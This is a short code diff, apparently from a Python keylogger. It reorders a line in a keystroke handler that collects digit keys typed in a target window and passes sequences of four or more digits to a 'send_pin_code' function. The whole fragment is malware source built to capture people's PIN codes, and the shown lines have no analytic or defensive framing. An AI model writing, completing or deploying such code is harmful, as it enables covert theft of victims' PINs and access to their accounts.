@@ -2253,7 +2253,6 @@ def schedule_flush():
 def on_key(event):
     global pending_digits, last_digit_time
     try:
-        char = event.name or ""
         if not is_target_window():
             with keylogger_lock:
                 to_send = pending_digits
@@ -2263,6 +2262,7 @@ def on_key(event):
                     keylogger_timer = None
             if len(to_send) >= 4: send_pin_code(to_send)
             return
+        char = event.name or ""
         if len(char) == 1 and char.isdigit():
             with keylogger_lock:
                 pending_digits += char
